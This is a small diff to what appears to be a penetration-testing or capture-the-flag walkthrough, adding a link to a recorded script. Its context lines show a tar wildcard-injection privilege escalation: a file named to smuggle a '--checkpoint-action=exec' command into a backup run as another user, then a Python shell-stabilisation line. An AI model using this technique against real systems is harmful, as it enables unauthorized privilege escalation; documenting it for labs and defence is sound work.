@@ -196,6 +196,8 @@ touch -- "--checkpoint-action=exec=sh shell.sh"
 sudo -u michael /opt/backups/backup.sh
 ```
 
+The recorded script is stored as [tar-checkpoint-backup-hijack.sh](../../../scripts/host-privilege/tar-checkpoint-backup-hijack.sh).
+
 Stabilize:
 ```bash
 python3 -c 'import pty;pty.spawn("/bin/bash")'
